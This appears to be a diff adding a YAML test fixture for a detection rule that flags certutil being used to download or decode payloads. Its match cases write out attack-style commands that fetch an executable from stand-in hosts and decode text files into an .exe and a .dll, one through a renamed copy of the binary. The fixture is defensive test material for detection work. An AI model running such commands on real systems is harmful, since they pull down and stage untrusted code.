@@ -1,0 +1,26 @@
+# Synthetic events for rules/proc_creation_certutil_download_decode.yml
+match:
+  - Image: 'C:\Windows\System32\certutil.exe'
+    OriginalFileName: 'CertUtil.exe'
+    CommandLine: 'certutil.exe -urlcache -split -f http://198.51.100.7/p.exe C:\Users\Public\p.exe'
+  - Image: 'C:\Windows\System32\certutil.exe'
+    OriginalFileName: 'CertUtil.exe'
+    CommandLine: 'certutil /verifyctl /f https://example.test/a.txt'
+  - Image: 'C:\Windows\System32\certutil.exe'
+    OriginalFileName: 'CertUtil.exe'
+    CommandLine: 'certutil -decode C:\Users\Public\b64.txt C:\Users\Public\p.exe'
+  - # Renamed copy, caught by OriginalFileName. Hex decode with a slash flag.
+    Image: 'C:\Users\Public\cu.exe'
+    OriginalFileName: 'CertUtil.exe'
+    CommandLine: 'cu.exe /decodehex C:\Users\Public\h.txt C:\Users\Public\p.dll'
+no_match:
+  - # Lists the URL cache, no download.
+    Image: 'C:\Windows\System32\certutil.exe'
+    OriginalFileName: 'CertUtil.exe'
+    CommandLine: 'certutil -urlcache *'
+  - Image: 'C:\Windows\System32\certutil.exe'
+    OriginalFileName: 'CertUtil.exe'
+    CommandLine: 'certutil -hashfile C:\Downloads\setup.exe SHA256'
+  - Image: 'C:\Windows\System32\certutil.exe'
+    OriginalFileName: 'CertUtil.exe'
+    CommandLine: 'certutil -encode C:\Data\in.bin C:\Data\out.txt'
